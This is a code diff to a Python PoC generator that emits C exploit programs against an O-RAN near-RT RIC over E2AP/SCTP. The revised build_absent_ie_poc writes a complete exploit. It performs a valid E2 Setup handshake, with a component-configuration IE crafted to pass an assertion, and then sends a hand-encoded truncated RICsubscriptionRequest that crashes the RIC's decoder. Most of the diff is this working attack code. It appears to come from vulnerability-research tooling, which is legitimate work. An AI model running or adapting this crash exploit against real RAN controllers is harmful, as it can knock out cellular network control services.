@@ -1158,17 +1158,19 @@ int main(void)
 def build_absent_ie_poc() -> str:
     """PoC for cfcc2d3f: absent mandatory IE in E2AP message.
 
-    Sends a RIC_SUBSCRIPTION_REQUEST with missing RICsubscriptionDetails
-    IE, causing the decoder to access NULL protocolIEs array element
-    and hit an assert.
+    Connects as an E2 node, completes a valid E2 Setup handshake (with
+    E2nodeComponentConfigAddition IE id=50 so the CCA assertion passes),
+    then sends a truncated RIC_SUBSCRIPTION_REQUEST with missing IEs.
+    The decoder accesses protocolIEs.list.array[n] without checking
+    presence, triggering assert or NULL dereference.
     """
     return """\
 /* PoC: Absent Mandatory IE (cfcc2d3f / absent_field)
  *
- * Connects as an E2 node, then sends a minimal/truncated
- * E2AP message that is missing mandatory IEs.
- * The RIC's decoder accesses protocolIEs.list.array[n] without
- * checking presence, triggering assert or NULL dereference.
+ * Connects as an E2 node (port 36421), completes a valid E2 Setup
+ * with CCA IE (id=50) so the RIC passes the len_cca>0 assertion,
+ * then sends a truncated RICsubscriptionRequest missing mandatory IEs.
+ * The decoder indexes past the end of protocolIEs.list.array → assert.
  */
 #include <stdio.h>
 #include <stdlib.h>
@@ -1178,66 +1180,211 @@ def build_absent_ie_poc() -> str:
 #include <sys/socket.h>
 #include <netinet/sctp.h>
 
+#include "E2AP-PDU.h"
+#include "InitiatingMessage.h"
+#include "SuccessfulOutcome.h"
+#include "ProtocolIE-Field.h"
+#include "GlobalE2node-ID.h"
+#include "GlobalE2node-gNB-ID.h"
+#include "RANfunction-Item.h"
+#include "E2nodeComponentConfigAddition-Item.h"
+#include "E2nodeComponentConfigAddition-List.h"
+#include "E2nodeComponentInterfaceNG.h"
+#include "E2nodeComponentID.h"
+#include "E2nodeComponentConfiguration.h"
+
 #define TARGET_IP   "127.0.0.1"
 #define TARGET_PORT 36421
 #define E2AP_PPID   18
 
-/* Hand-crafted truncated E2AP APER payload:
- * This is an InitiatingMessage with procedureCode=8 (RICsubscription)
- * but with only 1 IE instead of the required 3, causing the decoder
- * to index past the end of protocolIEs.list.array.
- *
- * APER encoding breakdown:
- *   00 08 00   -> InitiatingMessage, proc=8 (RICsubscription), criticality=reject
- *   xx         -> length
- *   00 00 01   -> 1 IE (should be 3)
- *   00 1d 00 05 00 00 00 01 00  -> RICrequestID (id=29): requestor=1, instance=0
- *
- * The decoder expects IE[1] = RANfunctionID and IE[2] = RICsubscriptionDetails
- * but they are absent, so protocolIEs.list.array[1] is NULL.
- */
-static const unsigned char truncated_sub_request[] = {
-    /* E2AP-PDU: initiatingMessage */
-    0x00, 0x08, 0x00,
-    /* Length: 14 bytes of value */
-    0x0e,
-    /* protocolIEs: count = 1 (should be 3) */
-    0x00, 0x00, 0x01,
-    /* IE 1: RICrequestID (id=29, criticality=reject) */
-    0x00, 0x1d, 0x00, 0x05,
-    /* Value: ricRequestorID=1, ricInstanceID=0 */
-    0x00, 0x00, 0x01, 0x00, 0x00
-};
+static int sctp_fd = -1;
 
-int main(void)
+static int sctp_connect(void)
 {
-    int fd, ret;
     struct sockaddr_in addr;
-
-    printf("[poc] Absent IE (truncated Subscription Request) test\\n");
-
-    fd = socket(AF_INET, SOCK_STREAM, IPPROTO_SCTP);
-    if (fd < 0) { perror("socket"); return 1; }
+    sctp_fd = socket(AF_INET, SOCK_STREAM, IPPROTO_SCTP);
+    if (sctp_fd < 0) { perror("socket"); return -1; }
 
     memset(&addr, 0, sizeof(addr));
     addr.sin_family = AF_INET;
     addr.sin_port = htons(TARGET_PORT);
     inet_pton(AF_INET, TARGET_IP, &addr.sin_addr);
 
-    if (connect(fd, (struct sockaddr *)&addr, sizeof(addr)) < 0) {
+    if (connect(sctp_fd, (struct sockaddr *)&addr, sizeof(addr)) < 0) {
         perror("connect");
-        close(fd);
+        close(sctp_fd);
+        return -1;
+    }
+    return 0;
+}
+
+static int send_pdu(E2AP_PDU_t *pdu)
+{
+    uint8_t buf[8192];
+    asn_enc_rval_t er = asn_encode_to_buffer(
+        NULL, ATS_ALIGNED_BASIC_PER, &asn_DEF_E2AP_PDU, pdu, buf, sizeof(buf));
+    if (er.encoded < 0) {
+        fprintf(stderr, "[poc] Encode failed: %s\\n",
+                er.failed_type ? er.failed_type->name : "?");
+        return -1;
+    }
+    int ret = sctp_sendmsg(sctp_fd, buf, (size_t)er.encoded,
+                           NULL, 0, htonl(E2AP_PPID), 0, 0, 0, 0);
+    if (ret < 0) { perror("sctp_sendmsg"); return -1; }
+    return ret;
+}
+
+static int recv_pdu(void)
+{
+    uint8_t buf[8192];
+    struct sctp_sndrcvinfo sinfo;
+    int flags = 0;
+    int ret = sctp_recvmsg(sctp_fd, buf, sizeof(buf), NULL, NULL, &sinfo, &flags);
+    return ret;
+}
+
+static int send_e2_setup(void)
+{
+    E2AP_PDU_t pdu;
+    memset(&pdu, 0, sizeof(pdu));
+    pdu.present = E2AP_PDU_PR_initiatingMessage;
+    pdu.choice.initiatingMessage = calloc(1, sizeof(InitiatingMessage_t));
+    InitiatingMessage_t *im = pdu.choice.initiatingMessage;
+    im->procedureCode = 1; /* E2setup */
+    im->criticality = 0;
+    im->value.present = InitiatingMessage__value_PR_E2setupRequest;
+    E2setupRequest_t *req = &im->value.choice.E2setupRequest;
+
+    /* IE 1: TransactionID */
+    E2setupRequestIEs_t *ie1 = calloc(1, sizeof(*ie1));
+    ie1->id = 49;
+    ie1->criticality = 0;
+    ie1->value.present = E2setupRequestIEs__value_PR_TransactionID;
+    ie1->value.choice.TransactionID = 7;
+    ASN_SEQUENCE_ADD(&req->protocolIEs.list, ie1);
+
+    /* IE 2: GlobalE2node-ID: gNB ID=77 (different from emu_agent ID=1) */
+    E2setupRequestIEs_t *ie2 = calloc(1, sizeof(*ie2));
+    ie2->id = 3;
+    ie2->criticality = 0;
+    ie2->value.present = E2setupRequestIEs__value_PR_GlobalE2node_ID;
+    GlobalE2node_ID_t *gid = &ie2->value.choice.GlobalE2node_ID;
+    gid->present = GlobalE2node_ID_PR_gNB;
+    gid->choice.gNB = calloc(1, sizeof(GlobalE2node_gNB_ID_t));
+    gid->choice.gNB->global_gNB_ID.plmn_id.buf = calloc(3, 1);
+    gid->choice.gNB->global_gNB_ID.plmn_id.size = 3;
+    gid->choice.gNB->global_gNB_ID.plmn_id.buf[0] = 0x05;
+    gid->choice.gNB->global_gNB_ID.plmn_id.buf[1] = 0xf5;
+    gid->choice.gNB->global_gNB_ID.plmn_id.buf[2] = 0x01;
+    gid->choice.gNB->global_gNB_ID.gnb_id.present = GNB_ID_Choice_PR_gnb_ID;
+    gid->choice.gNB->global_gNB_ID.gnb_id.choice.gnb_ID.buf = calloc(4, 1);
+    gid->choice.gNB->global_gNB_ID.gnb_id.choice.gnb_ID.size = 4;
+    gid->choice.gNB->global_gNB_ID.gnb_id.choice.gnb_ID.bits_unused = 4;
+    /* NB_ID = 77 → 77 << 4 = 0x4D0. 28 bits MSB-first. */
+    gid->choice.gNB->global_gNB_ID.gnb_id.choice.gnb_ID.buf[0] = 0x00;
+    gid->choice.gNB->global_gNB_ID.gnb_id.choice.gnb_ID.buf[1] = 0x00;
+    gid->choice.gNB->global_gNB_ID.gnb_id.choice.gnb_ID.buf[2] = 0x04;
+    gid->choice.gNB->global_gNB_ID.gnb_id.choice.gnb_ID.buf[3] = 0xD0;
+    ASN_SEQUENCE_ADD(&req->protocolIEs.list, ie2);
+
+    /* IE 3: RANfunctions-List (one KPM entry) */
+    E2setupRequestIEs_t *ie3 = calloc(1, sizeof(*ie3));
+    ie3->id = 10;
+    ie3->criticality = 0;
+    ie3->value.present = E2setupRequestIEs__value_PR_RANfunctions_List;
+    RANfunction_ItemIEs_t *rf = calloc(1, sizeof(*rf));
+    rf->id = 8;
+    rf->criticality = 0;
+    rf->value.present = RANfunction_ItemIEs__value_PR_RANfunction_Item;
+    rf->value.choice.RANfunction_Item.ranFunctionID = 148;
+    rf->value.choice.RANfunction_Item.ranFunctionRevision = 0;
+    const char *oid = "1.3.6.1.4.1.53148.1.2.2.2";
+    rf->value.choice.RANfunction_Item.ranFunctionOID.buf = (uint8_t *)strdup(oid);
+    rf->value.choice.RANfunction_Item.ranFunctionOID.size = strlen(oid);
+    rf->value.choice.RANfunction_Item.ranFunctionDefinition.buf = calloc(1, 1);
+    rf->value.choice.RANfunction_Item.ranFunctionDefinition.buf[0] = 0;
+    rf->value.choice.RANfunction_Item.ranFunctionDefinition.size = 1;
+    ASN_SEQUENCE_ADD(&ie3->value.choice.RANfunctions_List.list, rf);
+    ASN_SEQUENCE_ADD(&req->protocolIEs.list, ie3);
+
+    /* IE 4: E2nodeComponentConfigAddition (id=50) — REQUIRED for CCA assertion */
+    E2setupRequestIEs_t *ie4 = calloc(1, sizeof(*ie4));
+    ie4->id = 50;
+    ie4->criticality = 0;
+    ie4->value.present = E2setupRequestIEs__value_PR_E2nodeComponentConfigAddition_List;
+
+    E2nodeComponentConfigAddition_ItemIEs_t *cca_ie = calloc(1, sizeof(*cca_ie));
+    cca_ie->id = 51;
+    cca_ie->criticality = 0;
+    cca_ie->value.present =
+        E2nodeComponentConfigAddition_ItemIEs__value_PR_E2nodeComponentConfigAddition_Item;
+
+    E2nodeComponentConfigAddition_Item_t *cca =
+        &cca_ie->value.choice.E2nodeComponentConfigAddition_Item;
+
+    cca->e2nodeComponentInterfaceType = E2nodeComponentInterfaceType_ng;
+
+    cca->e2nodeComponentID.present = E2nodeComponentID_PR_e2nodeComponentInterfaceTypeNG;
+    E2nodeComponentInterfaceNG_t *ng = calloc(1, sizeof(*ng));
+    const char *amf = "amf-poc";
+    ng->amf_name.buf = (uint8_t *)strdup(amf);
+    ng->amf_name.size = strlen(amf);
+    cca->e2nodeComponentID.choice.e2nodeComponentInterfaceTypeNG = ng;
+
+    uint8_t dummy_req[] = {0x00};
+    cca->e2nodeComponentConfiguration.e2nodeComponentRequestPart.buf = calloc(1, 1);
+    cca->e2nodeComponentConfiguration.e2nodeComponentRequestPart.buf[0] = 0;
+    cca->e2nodeComponentConfiguration.e2nodeComponentRequestPart.size = 1;
+
+    cca->e2nodeComponentConfiguration.e2nodeComponentResponsePart.buf = calloc(1, 1);
+    cca->e2nodeComponentConfiguration.e2nodeComponentResponsePart.buf[0] = 0;
+    cca->e2nodeComponentConfiguration.e2nodeComponentResponsePart.size = 1;
+
+    ASN_SEQUENCE_ADD(&ie4->value.choice.E2nodeComponentConfigAddition_List.list, cca_ie);
+    ASN_SEQUENCE_ADD(&req->protocolIEs.list, ie4);
+
+    int ret = send_pdu(&pdu);
+    ASN_STRUCT_FREE_CONTENTS_ONLY(asn_DEF_E2AP_PDU, &pdu);
+    return ret > 0 ? 0 : -1;
+}
+
+/* Truncated RICsubscriptionRequest: 1 IE instead of required 3.
+ * Decoder indexes past protocolIEs.list.array → assert. */
+static const unsigned char truncated_sub_request[] = {
+    0x00, 0x08, 0x00,
+    0x0e,
+    0x00, 0x00, 0x01,
+    0x00, 0x1d, 0x00, 0x05,
+    0x00, 0x00, 0x01, 0x00, 0x00
+};
+
+int main(void)
+{
+    printf("[poc] Absent IE (truncated Subscription Request) test\\n");
+
+    if (sctp_connect() < 0) return 1;
+    printf("[poc] Connected to RIC on port %d.\\n", TARGET_PORT);
+
+    /* Step 1: E2 Setup with CCA IE (required to pass len_cca>0 assertion) */
+    printf("[poc] Step 1: Sending E2 Setup Request (with CCA)...\\n");
+    if (send_e2_setup() < 0) { close(sctp_fd); return 1; }
+
+    usleep(1000000);
+    int ret = recv_pdu();
+    printf("[poc] E2 Setup Response: %d bytes\\n", ret);
+    if (ret <= 0) {
+        printf("[poc] No E2 Setup Response (RIC may have crashed on setup).\\n");
+        close(sctp_fd);
         return 1;
     }
-    printf("[poc] Connected to RIC.\\n");
 
-    /* Send the truncated message directly */
-    printf("[poc] Sending truncated RICsubscriptionRequest...\\n");
-    ret = sctp_sendmsg(fd, truncated_sub_request, sizeof(truncated_sub_request),
+    /* Step 2: Send the truncated message */
+    printf("[poc] Step 2: Sending truncated RICsubscriptionRequest...\\n");
+    ret = sctp_sendmsg(sctp_fd, truncated_sub_request, sizeof(truncated_sub_request),
                        NULL, 0, htonl(E2AP_PPID), 0, 0, 0, 0);
     if (ret < 0) {
         perror("sctp_sendmsg");
-        close(fd);
+        close(sctp_fd);
         return 1;
     }
     printf("[poc] Sent %d bytes.\\n", ret);
@@ -1247,14 +1394,14 @@ int main(void)
     unsigned char buf[4096];
     struct sctp_sndrcvinfo sinfo;
     int flags = 0;
-    ret = sctp_recvmsg(fd, buf, sizeof(buf), NULL, NULL, &sinfo, &flags);
+    ret = sctp_recvmsg(sctp_fd, buf, sizeof(buf), NULL, NULL, &sinfo, &flags);
     if (ret > 0) {
         printf("[poc] Got %d bytes response.\\n", ret);
     } else {
         printf("[poc] No response (RIC may have crashed).\\n");
     }
 
-    close(fd);
+    close(sctp_fd);
     printf("[poc] Done.\\n");
     return 0;
 }
@@ -1308,12 +1455,12 @@ def get_poc_for_candidate(candidate: dict[str, Any]) -> tuple[str, str, bool, bo
     if pattern_id == "unchecked_reference":
         return build_forged_sub_response_poc(), "poc_forged_sub", False, True
 
-    # Absent field
+    # Absent field (E2 path: needs E2 Setup with CCA before the attack message)
     if pattern_id == "absent_field":
-        return build_absent_ie_poc(), "poc_absent_ie", False, False
+        return build_absent_ie_poc(), "poc_absent_ie", False, True
 
-    # Default: absent IE
+    # Default: absent IE (needs ASN.1 for E2 Setup preamble)
     if verdict_type in ("crash", "state_change"):
-        return build_absent_ie_poc(), f"poc_{candidate_id}", False, False
+        return build_absent_ie_poc(), f"poc_{candidate_id}", False, True
 
     return "", "", False, False
